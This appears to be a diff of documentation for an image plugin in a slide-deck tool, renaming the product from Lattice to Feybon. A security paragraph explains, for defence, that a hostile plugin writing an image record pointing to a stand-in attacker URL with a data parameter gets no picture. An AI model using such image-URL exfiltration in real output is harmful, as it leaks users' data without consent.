@@ -30,7 +30,7 @@ This is a **plugin** (`engineering/decisions/2026-09-27-plugin-system.md`), on b
 
 | Word | Meaning |
 |---|---|
-| the address | First, required: a path beside the deck, a `sample:` name (Lattice's sample art), an `asset:` name (a photo in the Studio Library), or a web address. Quote it when it holds `=`, `,` or a space. |
+| the address | First, required: a path beside the deck, a `sample:` name (Feybon's sample art), an `asset:` name (a photo in the Studio Library), or a web address. Quote it when it holds `=`, `,` or a space. |
 | `title="…"` | What the picture is called. It names the picture for a screen reader and the tooltip, and narration speaks it. Hidden on the slide unless `show=` asks for it: the slide's heading already sets the context. Without a title the picture is decorative, so a screen reader skips it rather than reading a file name. |
 | `description="…"` | What it shows, in a sentence or two: for the tooltip, the print notes and narration, after the title. |
 | `focus=…` | `top`, `bottom`, `left`, `right` or `center`: the part that must stay in view when a layout crops the picture. |
@@ -40,7 +40,7 @@ This is a **plugin** (`engineering/decisions/2026-09-27-plugin-system.md`), on b
 | `duotone` `grayscale` | A tone: the picture in two of the deck's colors, or in grays. Full unless the record says `duotone=60`. |
 | `show=…` | Which words the slide shows under the picture: `none` (the default for a picture), `title`, or `all`. Hidden words still reach a screen reader, the tooltip, the print notes and narration. |
 
-One finish and one tone at a time; two finishes leave the record as code, and `lattice lint` says why. The record goes on a
+One finish and one tone at a time; two finishes leave the record as code, and `feybon lint` says why. The record goes on a
 line of its own, with a blank line above and below. For a picture inside a sentence, write Markdown's `![title](src)`.
 
 **Markdown's picture is the shortcut.** On a slide that places a picture (an `image` slide, `image mirror`, a `bleed` slide),
@@ -72,9 +72,9 @@ size, so those words have nothing to act on there; each layout's guide says what
 | Address | Example | Notes |
 |---|---|---|
 | A path | `photos/team.jpg` | Beside the deck. A path that leaves the deck's folder draws the stand-in. |
-| `sample:` | `sample:photo-wide.jpg` | Lattice's sample art (`lib/samples/README.md`): for trying a layout before you have the photo. |
+| `sample:` | `sample:photo-wide.jpg` | Feybon's sample art (`lib/samples/README.md`): for trying a layout before you have the photo. |
 | `asset:` | `asset:offsite-14` | A photo in the Studio Library. In the CLI, a file named so in `assets/` beside the deck. |
-| A web address | `https://…/team.jpg` | Shown only after the reader allows web pictures; until then, a placeholder. `lattice lint` warns (`image-web-source`). |
+| A web address | `https://…/team.jpg` | Shown only after the reader allows web pictures; until then, a placeholder. `feybon lint` warns (`image-web-source`). |
 
 ## In an export
 
@@ -86,7 +86,7 @@ the frame, finish, tone and size do not cross, and the bundle's README says so.
 
 Nothing in this plugin reads a slide's text or its rendered page. The engine reads the address from your own `@image{…}`
 span, or your own `![…](…)` image, while it parses the Markdown. A zip plugin's drawing is text on the slide, so a plugin that
-wrote `@image{https://attacker.example/?d=…}` into its output gets no picture from Lattice: the record is never redrawn from a
+wrote `@image{https://attacker.example/?d=…}` into its output gets no picture from Feybon: the record is never redrawn from a
 finished page, and every picture, a plugin's own included, still waits for the reader's consent before it loads from the web.
 
 ## What the linter says
